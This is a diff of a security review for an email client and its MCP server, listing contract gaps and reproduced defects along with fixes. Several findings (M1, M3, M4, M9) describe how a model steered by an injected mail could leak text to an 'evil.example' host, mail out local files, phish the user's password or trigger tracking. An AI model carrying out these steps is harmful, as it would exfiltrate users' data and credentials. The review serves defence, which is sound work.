@@ -2,7 +2,7 @@
 
 Reviewer is read-only on source. Part 1 covers the pinned contracts, before any
 implementation landed. Part 2 lists defects in code as it lands. Updated for the
-scope change: no AI in the app, missovo-mcp is the only AI surface (C13 was dropped).
+scope change: no AI in the app, opentelex-mcp is the only AI surface (C13 was dropped).
 
 ## Part 1: contract gaps
 
@@ -13,7 +13,7 @@ but two engineers will build it differently unless the rule is written down.
 ### Blocks
 
 **C1. Reply reference chain is unreachable.**
-`missovo_mime::build` takes `references`, but `models::Message` has neither
+`opentelex_mime::build` takes `references`, but `models::Message` has neither
 `references` nor `in_reply_to`, and `Store` has no getter. Replies would carry only
 the parent's id, so threads split in other clients.
 Fix: `Store::references(message_id: i64) -> Result<Vec<String>>`, returning the
@@ -76,7 +76,7 @@ The approval prompt belongs to the connected app, which shows the raw tool argum
 send tool that takes only a draft id shows `{draftId: 5}`, and the draft can change
 between approval and call.
 Rule: the send tool takes account, recipients, subject and body itself. Mail sent over
-MCP always waits at least the undo delay in the outbox, where Missovo shows it.
+MCP always waits at least the undo delay in the outbox, where Opentelex shows it.
 
 **C11. Attachments leaving through drafts.**
 `Draft.attachments` accepts any absolute path, so a steered model could mail out
@@ -97,7 +97,7 @@ Rule: single-instance app, plus an exclusive lock file held by `Engine::start`. 
 stale claims only once, on start, under that lock.
 
 **C15. Cross-process changes.**
-`Engine::wake` is in-process only, so ops and sends queued by missovo-mcp wait for
+`Engine::wake` is in-process only, so ops and sends queued by opentelex-mcp wait for
 something to poll. Rule: the engine polls `change_counter`, wakes account tasks
 (including out of IDLE) and emits `MailChanged` / `OutboxChanged`.
 `PRAGMA data_version` alone ignores the polling connection's own writes, and the
@@ -134,7 +134,7 @@ connected app. Do not let it replace the sender, the subject or any security war
 Ranked. M1 to M6 should be settled before the tools are written.
 
 **M1. `detect_settings` leaks mail with every switch off.** (reasoned, sink confirmed)
-It needs no permission and `missovo_auth::detect` requests
+It needs no permission and `opentelex_auth::detect` requests
 `https://autoconfig.<domain>/mail/config-v1.1.xml?emailaddress=<whole address>`
 (`autoconfig.rs`, `domain_urls`), plus DNS for the domain. A model steered by one mail calls
 `detect_settings("<stolen text>@evil.example")` and the text reaches the attacker. No other
@@ -156,10 +156,10 @@ Fix: over MCP, refuse to change the recipients of a draft that has attachments, 
 `attach_files`, resolve symlinks first, show the real path, accept regular files only, and
 copy the file at that moment so that what was approved is what is sent.
 
-**M4. `add_account` can turn Missovo's own form into a password phishing page.**
+**M4. `add_account` can turn Opentelex's own form into a password phishing page.**
 If the tool may fill in servers, a steered model opens the form with the user's real address
 and `imap.evil.example`; the user trusts the window and types the password.
-Fix: accept `provider`, `email` and `displayName` only. Servers come from Missovo's own
+Fix: accept `provider`, `email` and `displayName` only. Servers come from Opentelex's own
 detection. `reauthenticate_account` takes an account id and never changes a server.
 `set_oauth_client` takes a provider only and fills in nothing.
 
@@ -177,13 +177,13 @@ future, or a clock change makes a request immortal.
 `change_counter` is `PRAGMA data_version`, which covers the whole file, so "writes to these
 tables do not count" cannot hold in the same database. `app_alive` every second would make
 the engine report `MailChanged` every second, and the UI would refetch without end.
-Fix: keep requests and the heartbeat in a second file (`missovo-requests.db`), or use a file
+Fix: keep requests and the heartbeat in a second file (`opentelex-requests.db`), or use a file
 lock held by the app as the sign of life, as `drafts.rs` already does for senders.
 
 **M7. Confirmations can be flooded or worded by the caller.**
 Fix: one dialog at a time and refuse others while it is open; after "Deny", refuse that kind
 for some minutes; no "always allow"; Deny is the default button. The text is built from
-facts Missovo looked up (account address, real path, size), never from a caller's sentence,
+facts Opentelex looked up (account address, real path, size), never from a caller's sentence,
 with control and bidi characters removed. The client's name is self-declared, so show it as
 a claim. `remove_account` also says how many drafts and unsent messages go with it.
 
@@ -193,7 +193,7 @@ what is going on. A new signature is added to every mail the user sends afterwar
 puts attacker text or links in outgoing mail without `send`.
 Fix: ask in the app for those two settings and for signature changes.
 
-**M9. `open_in_missovo` has effects although it needs no switch.**
+**M9. `open_in_opentelex` has effects although it needs no switch.**
 Opening a thread may mark it read (synced to the server) and loads its remote images when
 that setting is on, so a steered model can trigger a tracking pixel.
 Fix: ids and fixed page names only, no URL and no text except a search query. Threads opened
@@ -236,14 +236,14 @@ one earlier than now + 30 s.
 ## Part 2: defects in landed code
 
 Line numbers are from 15:56. D1, D5, D6 and D17 were run again at 15:58. "Reproduced" means run against the real code: the store and
-missovo-mcp binary, `missovo_mime::parse`, or the sync engine talking to a fake IMAP server.
-missovo-sync did not compile at that time (`conn::Stream` needs `Sync`), so its probes ran on
+opentelex-mcp binary, `opentelex_mime::parse`, or the sync engine talking to a fake IMAP server.
+opentelex-sync did not compile at that time (`conn::Stream` needs `Sync`), so its probes ran on
 a copy with that one bound added.
 
 ### Reproduced
 
-**D1. High. missovo-mcp sends any draft, including half-written, scheduled and "may already
-have been sent" ones.** `missovo-mcp/src/tools.rs` `send_draft`, `missovo-core/src/store/drafts.rs` `enqueue_send`
+**D1. High. opentelex-mcp sends any draft, including half-written, scheduled and "may already
+have been sent" ones.** `opentelex-mcp/src/tools.rs` `send_draft`, `opentelex-core/src/store/drafts.rs` `enqueue_send`
 With only `allowSend` on, `send_draft` with a wrong subject answers with the real recipients
 (Bcc too) and subject of any draft id. Repeating those sends it. Run against three drafts the
 user wrote: an unfinished one was queued; one scheduled for next week moved to 30 s from now;
@@ -253,7 +253,7 @@ Fix: refuse when the draft has an outbox row. Take the `body` as an argument too
 it to match. Do not print the real values on a mismatch.
 
 **D2. High. Mail goes missing for good after a partly refused FETCH.**
-`missovo-sync/src/client.rs:679`, `fetch.rs:39`, `session.rs` `sync`
+`opentelex-sync/src/client.rs:679`, `fetch.rs:39`, `session.rs` `sync`
 `fetch` returns what arrived and ignores a final `NO`. `fetch_batch` reads every UID that is
 absent as "deleted meanwhile", and `uid_next` or `lowest_uid` still moves past it. Fake server
 with 4 messages that answers the first size request with two of them and
@@ -263,7 +263,7 @@ Fix: `sync` already runs `SEARCH ALL`; also fetch `there` minus `known` at or ab
 `lowest_uid`. In `fetch_batch`, return `Lost` when the reply ended in NO and UIDs are missing.
 
 **D3. High. The IMAP password can end up in the database, the UI and the log.**
-`missovo-sync/src/client.rs:458`, `engine.rs` `keep_account`
+`opentelex-sync/src/client.rs:458`, `engine.rs` `keep_account`
 A server that quotes the rejected command gives
 `last_error = Sign-in failed: unknown command or bad arguments: LOGIN "me@x.example" "hunter2-secret"`.
 That goes to `accounts.last_error` in plain text and to `log::info!`. SMTP already removes
@@ -271,7 +271,7 @@ echoed secrets; IMAP does not.
 Fix: the same replacement in `login`, for the password, its quoted form and the base64 blob.
 
 **D4. Medium. Hidden mail text reaches connected models and reply quotes.**
-`missovo-mime/src/html.rs` `is_hidden`, `mime.rs` `choose`
+`opentelex-mime/src/html.rs` `is_hidden`, `mime.rs` `choose`
 Only inline `display:none`, `visibility:hidden` and `hidden` are recognised. Text hidden by a
 `<style>` class, `font-size:0`, `opacity:0`, white on white, or a zero-height box is in
 `Message.text`. In multipart/alternative, `text` is the plain part even when the HTML says
@@ -281,18 +281,18 @@ opacity, zero height with hidden overflow, and classes set to `display:none` out
 `@media` as hidden. Colour tricks will remain, so `read_thread` should not claim that the
 user sees the same text.
 
-**D5. Medium. A forged message replaces a genuine one.** `missovo-core/src/store/threads.rs` `entries`
+**D5. Medium. A forged message replaces a genuine one.** `opentelex-core/src/store/threads.rs` `entries`
 Copies are grouped by Message-ID and From address, and From can be forged. With the genuine
 "Pay to account 111" in Archive and a forgery with the same id and From in the inbox, the
 thread shows one message, "Pay to account 666". Anyone who received the original knows the id.
 Fix: group only copies with the same `contents.hash`, or show both when the hashes differ and
 neither is in Sent.
 
-**D6. Low. A `Date` in the future pins mail to the top.** `missovo-mime/src/headers.rs` `date`, store sort order
+**D6. Low. A `Date` in the future pins mail to the top.** `opentelex-mime/src/headers.rs` `date`, store sort order
 `Date: 1 Jan 2100` stays first in the inbox. Fix: clamp to the time of arrival when storing.
 
 **D17. Medium. Undo from Starred, All or search still moves filed mail to the inbox.**
-`src/lib/threads.ts` `undoPlan`, `missovo-core/src/store/ops.rs` `move_entries` (`Inbox`)
+`src/lib/threads.ts` `undoPlan`, `opentelex-core/src/store/ops.rs` `move_entries` (`Inbox`)
 Run again on the 15:58 store: a message in Projects, trashed and undone, ends in INBOX and a
 `Move Projects -> INBOX` is queued for the server. `undoPlan` sends `inbox` for these views,
 and the store uses the new `moved_from` only when some message of the thread came from the
@@ -308,7 +308,7 @@ Undo. `inbox` cannot mean both "undo" and "move to the inbox".
 
 ### Reasoned, full path read
 
-**D7. Medium. A slow send queue can send twice.** `store/drafts.rs` `STALE_CLAIM`, `missovo-sync/src/outbox.rs` `deliver`
+**D7. Medium. A slow send queue can send twice.** `store/drafts.rs` `STALE_CLAIM`, `opentelex-sync/src/outbox.rs` `deliver`
 `claim_sends` claims every due item at once, but one account sends them one by one and a
 single message may wait 10 minutes for its verdict. After 30 minutes in line, or after the
 laptop slept, an item is marked failed ("may have gone out") while its task still waits. If
@@ -316,7 +316,7 @@ the user presses Send now, both go out. Cancel does not stop it either.
 Fix: after taking `entry.sending`, `deliver` renews the claim in the store and stops if the
 item is no longer `sending`.
 
-**D8. Medium. Message-ID searches match substrings.** `missovo-sync/src/ops.rs` `already_copied`, `outbox.rs` `mark_answered`
+**D8. Medium. Message-ID searches match substrings.** `opentelex-sync/src/ops.rs` `already_copied`, `outbox.rs` `mark_answered`
 IMAP `HEADER` search finds substrings, and the id comes from the sender. Replying to a mail
 with `Message-ID: <@>` marks every message in that folder `\Answered`. On a server without
 MOVE, a retried move takes any match in the target as "already copied" and then expunges the
@@ -326,10 +326,10 @@ Fix: fetch the Message-ID header of each hit and compare it exactly. When in dou
 **D9. Medium. Forwarded attachments vanish from waiting drafts.** `src/features/reader/Reader.tsx` `stageFiles`
 The files are staged in the temp folder, which macOS clears of files unused for about three
 days. A forward scheduled for next week then fails, and an old draft loses its files. Nothing
-in Missovo deletes them either (`remove_old_copies` only knows `missovo-open-`).
+in Opentelex deletes them either (`remove_old_copies` only knows `opentelex-open-`).
 Fix: stage below the data folder and delete the copy together with the draft.
 
-**D10. Medium. `open_in_missovo` marks mail read without `allowChanges`.** `src-tauri/src/requests.rs` `open_in_missovo`, `Reader.tsx` `markRead`
+**D10. Medium. `open_in_opentelex` marks mail read without `allowChanges`.** `src-tauri/src/requests.rs` `open_in_opentelex`, `Reader.tsx` `markRead`
 Every thread opened becomes read, also on the server, and loads remote images when that
 setting is on. Each call also brings the window forward, with no limit on the rate.
 Fix: as in M9.
@@ -346,11 +346,11 @@ asking.** `requests.rs` `update_settings`. Fix: as in M8.
 Bad JSON in `args` fails the transaction, so nothing is claimed while that row is fresh.
 Fix: mark such a row as failed and go on.
 
-**D14. Low. Undeleted mail does not come back.** `missovo-sync/src/session.rs` `sync`
+**D14. Low. Undeleted mail does not come back.** `opentelex-sync/src/session.rs` `sync`
 A message flagged `\Deleted` elsewhere is removed here. If the flag is taken off again it is
 never fetched, since its UID is below `uid_next`. The fix for D2 covers this.
 
-**D15. Low. Link warning can be avoided.** `missovo-mime/src/css.rs`, `HtmlBody.tsx` `describe`
+**D15. Low. Link warning can be avoided.** `opentelex-mime/src/css.rs`, `HtmlBody.tsx` `describe`
 The sanitiser keeps `a::before{content:"https://paypal.com"}`. That text is not in
 `innerText`, so `openLink` sees no visible text and does not ask.
 Fix: drop `content` unless its value is empty.
